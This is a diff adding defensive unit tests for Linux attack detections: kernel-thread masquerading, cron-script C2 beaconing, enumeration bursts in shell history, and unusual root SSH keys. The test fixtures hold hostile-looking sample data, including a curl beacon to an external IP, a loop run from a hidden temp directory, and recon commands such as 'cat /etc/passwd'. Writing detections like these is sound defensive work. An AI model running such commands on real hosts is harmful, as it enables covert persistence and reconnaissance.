@@ -1,0 +1,91 @@
+"""Deterministic Linux attack detections added after the raw-collection test (2026-12-21):
+masquerading process, cron-body C2 beacon, host-enumeration burst, and an unusual root SSH key.
+Each has a benign counter-case so it does not fire on normal admin/service activity.
+"""
+import os
+import sys
+import unittest
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+for _p in (os.path.join(ROOT, "tests"), os.path.join(ROOT, "modules/backend")):
+    if _p not in sys.path:
+        sys.path.insert(0, _p)
+
+import _optional_deps  # noqa: F401,E402
+from services.fusion import correlate  # noqa: E402
+from services.fusion.mappers.agentic import map_agentic  # noqa: E402
+
+HOST = {"C.aaa": "lnx-01"}
+
+
+def fuse(collected):
+    ents, rels = map_agentic(collected, run_id="r1", hostnames=HOST)
+    g = correlate.assemble("c", [(ents, rels)], ["r1"], min_severity="informational")
+    return g
+
+
+def titles(g):
+    return " || ".join(f.title for f in g.findings)
+
+
+class Masquerade(unittest.TestCase):
+    def test_a_bracketed_name_on_a_real_binary_is_flagged(self):
+        g = fuse({"Linux.Sys.Pslist": [{"Pid": 2790, "Name": "sh", "Exe": "/usr/bin/dash",
+                                        "CommandLine": "[kworker/0:2] -c while sleep 900; do /tmp/.x/k; done",
+                                        "ClientId": "C.aaa", "Hostname": "lnx-01"}]})
+        self.assertIn("masquerading as a kernel thread", titles(g).lower())
+
+    def test_a_real_kernel_thread_and_a_normal_process_are_not(self):
+        g = fuse({"Linux.Sys.Pslist": [
+            {"Pid": 7, "Name": "kworker/0:0", "Exe": "", "CommandLine": "", "ClientId": "C.aaa", "Hostname": "lnx-01"},
+            {"Pid": 900, "Name": "nginx", "Exe": "/usr/sbin/nginx", "CommandLine": "nginx: worker process",
+             "ClientId": "C.aaa", "Hostname": "lnx-01"}]})
+        self.assertNotIn("masquerading", titles(g).lower())
+
+
+class CronBeacon(unittest.TestCase):
+    def test_a_temp_dir_cron_script_hitting_an_external_ip_is_a_beacon(self):
+        g = fuse({"Linux.Sys.Crontab/CronScripts": [
+            {"OSPath": "/var/tmp/.sys/update.sh", "Content": "#!/bin/sh\ncurl -s http://203.0.113.50/beacon",
+             "ClientId": "C.aaa", "Hostname": "lnx-01"}]})
+        self.assertIn("beaconing to an external address", titles(g).lower())
+        self.assertTrue(any(e.type == "ioc" and e.label == "203.0.113.50" for e in g.entities.values()))
+
+    def test_the_backup_cron_and_apt_mirror_do_not_fire(self):
+        g = fuse({"Linux.Sys.Crontab": [
+            {"Command": "tar -czf /var/backups/etc.tgz /etc", "Path": "/etc/cron.d/etc-backup", "Hostname": "lnx-01", "ClientId": "C.aaa"}],
+            "Linux.Sys.Crontab/CronScripts": [
+            {"OSPath": "/etc/cron.daily/apt-compat", "Content": "#!/bin/sh\napt-get -q update  # 192.168.1.1 internal",
+             "Hostname": "lnx-01", "ClientId": "C.aaa"}]})
+        self.assertNotIn("beaconing", titles(g).lower())        # private IP + standard cron dir
+
+
+class ReconBurst(unittest.TestCase):
+    def test_an_enumeration_cluster_in_one_history_is_flagged(self):
+        g = fuse({"Linux.Sys.BashHistory": [{"OSPath": "/home/deploy/.bash_history", "Line": c, "Hostname": "lnx-01", "ClientId": "C.aaa"}
+                                            for c in ("id", "uname -a", "cat /etc/passwd", "ps aux", "ss -tanp")]})
+        self.assertIn("enumeration in deploy shell history", titles(g).lower())
+
+    def test_normal_admin_history_is_not(self):
+        g = fuse({"Linux.Sys.BashHistory": [{"OSPath": "/home/opsadmin/.bash_history", "Line": c, "Hostname": "lnx-01", "ClientId": "C.aaa"}
+                                            for c in ("sudo apt-get update", "sudo systemctl restart app", "tail -n 200 /var/log/syslog", "df -h")]})
+        self.assertNotIn("enumeration", titles(g).lower())
+
+
+class RootKey(unittest.TestCase):
+    def test_a_root_key_with_a_non_standard_comment_is_a_lead(self):
+        g = fuse({"Linux.Ssh.AuthorizedKeys": [{"OSPath": "/root/.ssh/authorized_keys", "comment": "mail",
+                                                "keytype": "ssh-ed25519", "Hostname": "lnx-01", "ClientId": "C.aaa"}]})
+        self.assertIn("unusual ssh key granting root login", titles(g).lower())
+
+    def test_a_user_key_and_a_root_key_with_a_proper_comment_are_not(self):
+        g = fuse({"Linux.Ssh.AuthorizedKeys": [
+            {"OSPath": "/home/deploy/.ssh/authorized_keys", "comment": "deploy@corp.example", "keytype": "ssh-ed25519",
+             "Hostname": "lnx-01", "ClientId": "C.aaa"},
+            {"OSPath": "/root/.ssh/authorized_keys", "comment": "root@admin-host", "keytype": "ssh-ed25519",
+             "Hostname": "lnx-01", "ClientId": "C.aaa"}]})
+        self.assertNotIn("unusual ssh key", titles(g).lower())
+
+
+if __name__ == "__main__":
+    unittest.main()
